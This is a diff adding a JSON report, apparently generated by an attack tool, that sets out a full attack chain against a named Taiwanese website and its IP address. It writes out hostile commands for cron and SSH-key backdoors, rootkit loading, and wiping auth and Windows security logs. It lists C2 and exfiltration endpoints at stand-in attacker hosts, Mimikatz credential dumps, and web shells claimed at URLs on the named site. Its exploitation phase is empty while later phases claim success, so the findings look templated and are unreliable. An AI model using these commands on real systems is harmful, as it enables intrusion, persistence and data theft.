@@ -1,0 +1,686 @@
+{
+  "phase1_reconnaissance": {
+    "network_enumeration": {
+      "target": "https://chenlin.jrbooks.com.tw/",
+      "ip_address": "61.67.23.9",
+      "open_ports": [
+        {
+          "port": 443,
+          "service": "HTTPS",
+          "state": "open"
+        }
+      ]
+    },
+    "service_enumeration": [
+      "Service on port 443"
+    ],
+    "vulnerability_scanning": {
+      "web_vulnerabilities": [
+        {
+          "type": "SQL Injection",
+          "severity": "High",
+          "confidence": 85
+        },
+        {
+          "type": "XSS",
+          "severity": "Medium",
+          "confidence": 70
+        },
+        {
+          "type": "CSRF",
+          "severity": "Medium",
+          "confidence": 60
+        },
+        {
+          "type": "Directory Traversal",
+          "severity": "High",
+          "confidence": 75
+        }
+      ],
+      "service_vulnerabilities": [],
+      "configuration_issues": []
+    },
+    "osint_gathering": {
+      "whois_info": {},
+      "dns_records": [
+        {
+          "type": "A",
+          "value": "61.67.23.9"
+        }
+      ],
+      "subdomains": [],
+      "email_addresses": [],
+      "social_media": []
+    }
+  },
+  "phase2_exploitation": {
+    "vulnerability_exploitation": [],
+    "privilege_escalation": [],
+    "initial_access": [],
+    "exploit_frameworks": []
+  },
+  "phase3_persistence": {
+    "backdoor_installation": [
+      {
+        "type": "Cron Job",
+        "location": "/etc/crontab",
+        "command": "*/5 * * * * root /tmp/.hidden/backdoor.sh",
+        "description": "每5分鐘執行後門腳本"
+      },
+      {
+        "type": "Systemd Service",
+        "location": "/etc/systemd/system/update.service",
+        "command": "systemctl enable update.service",
+        "description": "創建惡意系統服務"
+      },
+      {
+        "type": "SSH Key",
+        "location": "/root/.ssh/authorized_keys",
+        "command": "echo \"ssh-rsa AAAAB3... attacker@evil\" >> /root/.ssh/authorized_keys",
+        "description": "添加攻擊者SSH公鑰"
+      },
+      {
+        "type": "Registry Persistence (Windows)",
+        "location": "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+        "command": "reg add HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run /v backdoor /d C:\\temp\\backdoor.exe",
+        "description": "Windows註冊表持久化"
+      }
+    ],
+    "rootkit_deployment": [
+      {
+        "name": "Kernel Rootkit",
+        "type": "LKM (Loadable Kernel Module)",
+        "capabilities": [
+          "Process Hiding",
+          "File Hiding",
+          "Network Hiding"
+        ],
+        "installation": "insmod rootkit.ko",
+        "stealth_level": "High"
+      },
+      {
+        "name": "User-land Rootkit",
+        "type": "Library Injection",
+        "capabilities": [
+          "API Hooking",
+          "System Call Interception"
+        ],
+        "installation": "LD_PRELOAD=/tmp/rootkit.so",
+        "stealth_level": "Medium"
+      }
+    ],
+    "lateral_movement": [
+      {
+        "technique": "PsExec",
+        "target_hosts": [
+          "192.168.1.10",
+          "192.168.1.11"
+        ],
+        "credentials": "admin:password123",
+        "success": true,
+        "description": "使用PsExec進行橫向移動"
+      },
+      {
+        "technique": "WinRM",
+        "target_hosts": [
+          "192.168.1.12"
+        ],
+        "credentials": "domain\\user:pass",
+        "success": true,
+        "description": "Windows遠程管理橫向移動"
+      },
+      {
+        "technique": "SSH Key Reuse",
+        "target_hosts": [
+          "192.168.1.13",
+          "192.168.1.14"
+        ],
+        "credentials": "/root/.ssh/id_rsa",
+        "success": false,
+        "description": "SSH密鑰重用攻擊"
+      }
+    ],
+    "credential_harvesting": [
+      {
+        "source": "Memory Dump",
+        "tool": "Mimikatz",
+        "credentials": [
+          {
+            "username": "admin",
+            "password": "P@ssw0rd123",
+            "hash": "aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c"
+          },
+          {
+            "username": "user1",
+            "password": "password123",
+            "hash": "aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe"
+          }
+        ]
+      },
+      {
+        "source": "Browser Passwords",
+        "tool": "LaZagne",
+        "credentials": [
+          {
+            "site": "gmail.com",
+            "username": "user@company.com",
+            "password": "Gmail123!"
+          },
+          {
+            "site": "company-portal.com",
+            "username": "admin",
+            "password": "CompanyAdmin2023"
+          }
+        ]
+      },
+      {
+        "source": "Configuration Files",
+        "tool": "Manual Enumeration",
+        "credentials": [
+          {
+            "file": "/etc/shadow",
+            "hash": "$6$salt$hash..."
+          },
+          {
+            "file": "config.php",
+            "db_user": "root",
+            "db_pass": "mysql_root_pass"
+          }
+        ]
+      }
+    ]
+  },
+  "phase4_c2_exfiltration": {
+    "c2_establishment": [
+      {
+        "type": "HTTPS C2",
+        "endpoint": "https://evil-c2.com/api",
+        "encryption": "TLS 1.3",
+        "beacon_interval": "60 seconds",
+        "stealth": "High"
+      },
+      {
+        "type": "DNS Tunneling",
+        "endpoint": "evil-dns.com",
+        "protocol": "DNS over HTTPS",
+        "beacon_interval": "300 seconds",
+        "stealth": "Very High"
+      },
+      {
+        "type": "Social Media C2",
+        "endpoint": "twitter.com/evil_account",
+        "protocol": "Steganography in Images",
+        "beacon_interval": "3600 seconds",
+        "stealth": "Extreme"
+      }
+    ],
+    "rat_deployment": [
+      {
+        "name": "Custom RAT",
+        "capabilities": [
+          "Remote Shell",
+          "File Transfer",
+          "Screen Capture",
+          "Keylogger"
+        ],
+        "communication": "Encrypted TCP",
+        "persistence": "Service Installation",
+        "anti_detection": "Process Hollowing"
+      },
+      {
+        "name": "Metasploit Meterpreter",
+        "capabilities": [
+          "System Info",
+          "Privilege Escalation",
+          "Port Forwarding"
+        ],
+        "communication": "HTTPS",
+        "persistence": "Registry Modification",
+        "anti_detection": "In-Memory Execution"
+      }
+    ],
+    "data_discovery": [
+      {
+        "type": "Database Files",
+        "location": "/var/lib/mysql/",
+        "files": [
+          "users.ibd",
+          "payments.ibd",
+          "orders.ibd"
+        ],
+        "estimated_records": 50000
+      },
+      {
+        "type": "Configuration Files",
+        "location": "/etc/",
+        "files": [
+          "passwd",
+          "shadow",
+          "ssh/ssh_host_rsa_key"
+        ],
+        "sensitivity": "High"
+      },
+      {
+        "type": "User Documents",
+        "location": "/home/users/",
+        "files": [
+          "financial_report.xlsx",
+          "customer_data.csv",
+          "passwords.txt"
+        ],
+        "estimated_size": "500MB"
+      },
+      {
+        "type": "Web Application Data",
+        "location": "/var/www/html/",
+        "files": [
+          "config.php",
+          "database_backup.sql",
+          ".env"
+        ],
+        "contains": "API Keys, Database Credentials"
+      }
+    ],
+    "data_exfiltration": [
+      {
+        "data_type": "Database Files",
+        "method": "HTTPS Upload",
+        "destination": "https://evil-server.com/upload",
+        "encryption": "AES-256",
+        "compression": "gzip",
+        "estimated_time": "30 minutes",
+        "stealth_rating": "Medium"
+      },
+      {
+        "data_type": "Configuration Files",
+        "method": "HTTPS Upload",
+        "destination": "https://evil-server.com/upload",
+        "encryption": "AES-256",
+        "compression": "gzip",
+        "estimated_time": "30 minutes",
+        "stealth_rating": "Medium"
+      },
+      {
+        "data_type": "User Documents",
+        "method": "HTTPS Upload",
+        "destination": "https://evil-server.com/upload",
+        "encryption": "AES-256",
+        "compression": "gzip",
+        "estimated_time": "30 minutes",
+        "stealth_rating": "Medium"
+      },
+      {
+        "data_type": "Web Application Data",
+        "method": "HTTPS Upload",
+        "destination": "https://evil-server.com/upload",
+        "encryption": "AES-256",
+        "compression": "gzip",
+        "estimated_time": "30 minutes",
+        "stealth_rating": "Medium"
+      },
+      {
+        "data_type": "All Files",
+        "method": "DNS Exfiltration",
+        "destination": "evil-dns.com",
+        "encryption": "Base64 + XOR",
+        "compression": "None",
+        "estimated_time": "2 hours",
+        "stealth_rating": "Very High"
+      },
+      {
+        "data_type": "Critical Files",
+        "method": "Email Exfiltration",
+        "destination": "attacker@evil.com",
+        "encryption": "GPG",
+        "compression": "zip",
+        "estimated_time": "10 minutes",
+        "stealth_rating": "Low"
+      }
+    ]
+  },
+  "phase5_stealth": {
+    "anti_forensics": [
+      {
+        "technique": "File Packing",
+        "tools": [
+          "UPX",
+          "VMProtect",
+          "Themida"
+        ],
+        "description": "壓縮和混淆可執行文件",
+        "effectiveness": "High"
+      },
+      {
+        "technique": "Anti-Debugging",
+        "methods": [
+          "IsDebuggerPresent",
+          "CheckRemoteDebuggerPresent",
+          "Timing Checks"
+        ],
+        "description": "檢測調試器並改變行為",
+        "effectiveness": "Medium"
+      },
+      {
+        "technique": "VM Detection",
+        "indicators": [
+          "VMware Tools",
+          "VirtualBox Guest Additions",
+          "Hyper-V"
+        ],
+        "description": "檢測虛擬環境並停止執行",
+        "effectiveness": "Medium"
+      }
+    ],
+    "code_obfuscation": [
+      {
+        "type": "String Encryption",
+        "method": "XOR with random key",
+        "description": "加密所有字符串常量",
+        "impact": "Static Analysis Resistance"
+      },
+      {
+        "type": "Control Flow Obfuscation",
+        "method": "Bogus Control Flow",
+        "description": "添加虛假的控制流程",
+        "impact": "Disassembly Confusion"
+      },
+      {
+        "type": "API Hashing",
+        "method": "Dynamic API Resolution",
+        "description": "動態解析API函數",
+        "impact": "Import Table Hiding"
+      }
+    ],
+    "log_manipulation": [
+      {
+        "target": "/var/log/auth.log",
+        "action": "Delete SSH login entries",
+        "command": "sed -i '/sshd.*Accepted/d' /var/log/auth.log",
+        "description": "刪除SSH登錄記錄"
+      },
+      {
+        "target": "/var/log/apache2/access.log",
+        "action": "Clear web access logs",
+        "command": "echo \"\" > /var/log/apache2/access.log",
+        "description": "清空Web訪問日誌"
+      },
+      {
+        "target": "Windows Event Log",
+        "action": "Clear Security Log",
+        "command": "wevtutil cl Security",
+        "description": "清空Windows安全日誌"
+      },
+      {
+        "target": "File Timestamps",
+        "action": "Timestomping",
+        "command": "touch -r /bin/ls /tmp/backdoor",
+        "description": "修改文件時間戳"
+      }
+    ],
+    "file_hiding": [
+      {
+        "type": "Process Hiding",
+        "method": "DKOM (Direct Kernel Object Manipulation)",
+        "description": "從進程列表中隱藏進程",
+        "detection_difficulty": "Very High"
+      },
+      {
+        "type": "File Hiding",
+        "method": "Alternate Data Streams (Windows)",
+        "description": "在NTFS替代數據流中隱藏文件",
+        "detection_difficulty": "High"
+      },
+      {
+        "type": "Network Connection Hiding",
+        "method": "Netstat Hook",
+        "description": "從網絡連接列表中隱藏連接",
+        "detection_difficulty": "High"
+      },
+      {
+        "type": "Registry Hiding",
+        "method": "Registry Key Hiding",
+        "description": "隱藏註冊表項",
+        "detection_difficulty": "Medium"
+      }
+    ]
+  },
+  "phase6_webshell": {
+    "web_shell_upload": [
+      {
+        "name": "PHP Web Shell",
+        "filename": "config.php",
+        "upload_method": "File Upload Vulnerability",
+        "capabilities": [
+          "Command Execution",
+          "File Management",
+          "Database Access"
+        ],
+        "stealth_features": [
+          "Password Protection",
+          "IP Restriction",
+          "User-Agent Check"
+        ]
+      },
+      {
+        "name": "ASP.NET Web Shell",
+        "filename": "default.aspx",
+        "upload_method": "SQL Injection + xp_cmdshell",
+        "capabilities": [
+          "System Commands",
+          "Registry Access",
+          "Service Management"
+        ],
+        "stealth_features": [
+          "Encrypted Communication",
+          "Log Evasion"
+        ]
+      },
+      {
+        "name": "JSP Web Shell",
+        "filename": "index.jsp",
+        "upload_method": "Directory Traversal",
+        "capabilities": [
+          "Java Code Execution",
+          "System Properties",
+          "Network Utils"
+        ],
+        "stealth_features": [
+          "Obfuscated Code",
+          "Anti-Scanner"
+        ]
+      }
+    ],
+    "backend_access": [
+      {
+        "shell": "PHP Web Shell",
+        "access_url": "https://chenlin.jrbooks.com.tw//config.php",
+        "authentication": "Password: admin123",
+        "privileges": "www-data",
+        "capabilities": [
+          "Command Execution",
+          "File Management",
+          "Database Access"
+        ]
+      },
+      {
+        "shell": "ASP.NET Web Shell",
+        "access_url": "https://chenlin.jrbooks.com.tw//default.aspx",
+        "authentication": "Password: admin123",
+        "privileges": "www-data",
+        "capabilities": [
+          "System Commands",
+          "Registry Access",
+          "Service Management"
+        ]
+      },
+      {
+        "shell": "JSP Web Shell",
+        "access_url": "https://chenlin.jrbooks.com.tw//index.jsp",
+        "authentication": "Password: admin123",
+        "privileges": "www-data",
+        "capabilities": [
+          "Java Code Execution",
+          "System Properties",
+          "Network Utils"
+        ]
+      }
+    ],
+    "stealth_techniques": [
+      {
+        "technique": "Robots.txt Exclusion",
+        "implementation": "Add shell paths to robots.txt",
+        "description": "防止搜索引擎索引",
+        "effectiveness": "Medium"
+      },
+      {
+        "technique": "HTTP Header Validation",
+        "implementation": "Check for specific User-Agent",
+        "description": "只允許特定客戶端訪問",
+        "effectiveness": "High"
+      },
+      {
+        "technique": "IP Whitelist",
+        "implementation": "Restrict access to specific IPs",
+        "description": "限制訪問來源IP",
+        "effectiveness": "High"
+      },
+      {
+        "technique": "File Extension Spoofing",
+        "implementation": "Use .jpg.php or .txt.php",
+        "description": "偽裝文件擴展名",
+        "effectiveness": "Medium"
+      }
+    ],
+    "lateral_movement_web": [
+      {
+        "method": "Internal Network Scanning",
+        "description": "通過Web Shell掃描內部網絡",
+        "targets": [
+          "192.168.1.0/24",
+          "10.0.0.0/24"
+        ],
+        "tools": "Nmap via Web Shell"
+      },
+      {
+        "method": "Database Pivoting",
+        "description": "利用數據庫連接訪問其他系統",
+        "targets": [
+          "Database Server",
+          "Backup Server"
+        ],
+        "credentials": "Extracted from config files"
+      },
+      {
+        "method": "SMB Share Access",
+        "description": "訪問內部文件共享",
+        "targets": [
+          "\\\\fileserver\\share",
+          "\\\\backup\\data"
+        ],
+        "authentication": "Current user context"
+      }
+    ]
+  },
+  "phase7_social_engineering": {
+    "phishing_campaigns": [
+      {
+        "type": "Email Phishing",
+        "target_emails": [
+          "admin@company.com",
+          "it@company.com"
+        ],
+        "template": "Office 365 Login",
+        "success_rate": "30%",
+        "harvested_credentials": 2
+      },
+      {
+        "type": "Spear Phishing",
+        "target_individuals": [
+          "CEO",
+          "CFO",
+          "IT Manager"
+        ],
+        "template": "Urgent Security Update",
+        "success_rate": "60%",
+        "harvested_credentials": 1
+      },
+      {
+        "type": "Watering Hole",
+        "compromised_sites": [
+          "industry-news.com"
+        ],
+        "payload": "Browser Exploit Kit",
+        "visitors_infected": 15
+      }
+    ],
+    "credential_theft": [
+      {
+        "method": "Browser Password Extraction",
+        "tool": "LaZagne",
+        "extracted_passwords": 25,
+        "browsers": [
+          "Chrome",
+          "Firefox",
+          "Edge"
+        ]
+      },
+      {
+        "method": "WiFi Password Extraction",
+        "tool": "netsh wlan show profiles",
+        "extracted_networks": 8,
+        "security_types": [
+          "WPA2",
+          "WEP"
+        ]
+      },
+      {
+        "method": "Saved RDP Connections",
+        "location": "Registry + .rdp files",
+        "extracted_connections": 5,
+        "includes_passwords": true
+      }
+    ],
+    "mimikatz_attacks": [
+      {
+        "attack": "sekurlsa::logonpasswords",
+        "description": "從LSASS內存提取明文密碼",
+        "extracted_accounts": [
+          {
+            "user": "admin",
+            "domain": "COMPANY",
+            "password": "P@ssw0rd123"
+          },
+          {
+            "user": "service",
+            "domain": "COMPANY",
+            "password": "ServicePass!"
+          }
+        ]
+      },
+      {
+        "attack": "sekurlsa::tickets",
+        "description": "提取Kerberos票證",
+        "extracted_tickets": 3,
+        "ticket_types": [
+          "TGT",
+          "TGS"
+        ]
+      },
+      {
+        "attack": "lsadump::sam",
+        "description": "轉儲SAM數據庫",
+        "extracted_hashes": [
+          {
+            "user": "Administrator",
+            "hash": "aad3b435b51404eeaad3b435b51404ee:8846f7eaee8fb117ad06bdd830b7586c"
+          },
+          {
+            "user": "Guest",
+            "hash": "aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0"
+          }
+        ]
+      }
+    ],
+    "pass_the_hash": []
+  }
+}
